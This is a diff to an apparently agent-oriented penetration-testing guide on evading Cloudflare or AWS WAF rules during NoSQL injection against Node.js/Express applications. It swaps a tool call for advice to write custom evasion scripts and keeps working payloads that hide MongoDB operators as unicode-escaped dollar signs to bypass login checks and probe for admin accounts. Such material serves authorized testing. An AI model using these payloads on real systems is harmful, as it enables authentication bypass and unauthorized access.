@@ -249,13 +249,7 @@ Many Node.js/Express applications use different body-parsing middleware for form
 
 ### 2. Autonomous WAF Evasion via Unicode Escapes
 When Cloudflare or AWS WAF blocks literal `$gt`, `$ne`, or `$regex` keys:
-- Invoke `generate_waf_evasion_variants`:
-  ```json
-  generate_waf_evasion_variants(
-    payload='{"username": {"$gt": ""}}',
-    vulnerability_type="nosql_injection"
-  )
-  ```
+- Craft NoSQL evasion mutations in custom scripts (e.g. `$where` functions, regex pattern matching, parameter pollution).
 - Replay JSON payloads with unicode-escaped dollar signs:
   - `{"username": {"\u0024gt": ""}}`
   - `{"password": {"\u0024regex": "^admin"}}`
